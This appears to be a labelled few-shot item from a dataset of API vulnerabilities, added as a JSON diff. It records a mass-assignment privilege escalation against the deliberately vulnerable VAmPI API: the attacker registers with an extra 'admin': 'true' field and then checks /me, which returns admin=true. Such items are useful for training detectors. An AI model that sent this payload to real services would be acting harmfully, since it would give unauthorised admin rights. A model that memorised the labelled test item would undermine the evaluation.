@@ -1,0 +1,58 @@
+{
+  "id": "api3_pos_01",
+  "split": "fewshot",
+  "type": "positive",
+  "target_category": "API3:2023-BOPLA",
+  "variant": "privileged_field_on_registration",
+  "origin": "vampi/capture",
+  "evidence_level": "confirmed",
+  "input": {
+    "request_sequence": [
+      {
+        "step": "baseline",
+        "request": "GET /me",
+        "body": {
+          "username": "user",
+          "password": "<PASSWORD>"
+        },
+        "response_excerpt": {
+          "admin": false
+        }
+      },
+      {
+        "step": "probe",
+        "request": "POST /users/v1/register",
+        "body": {
+          "username": "user_new",
+          "password": "<PASSWORD>",
+          "email": "<EMAIL>",
+          "admin": "true"
+        },
+        "response_excerpt": {
+          "status": "success"
+        }
+      },
+      {
+        "step": "setup",
+        "request": "POST /users/v1/login"
+      },
+      {
+        "step": "verify",
+        "request": "GET /me",
+        "body": {
+          "username": "user_new",
+          "password": "<PASSWORD>"
+        },
+        "response_excerpt": {
+          "admin": true
+        }
+      }
+    ]
+  },
+  "rationale": "The extra 'admin' field in the registration body was accepted, and /me then returned admin=true for the new user.",
+  "label": {
+    "vulnerable": true,
+    "category": "API3:2023-BOPLA",
+    "cwe_id": "CWE-915"
+  }
+}
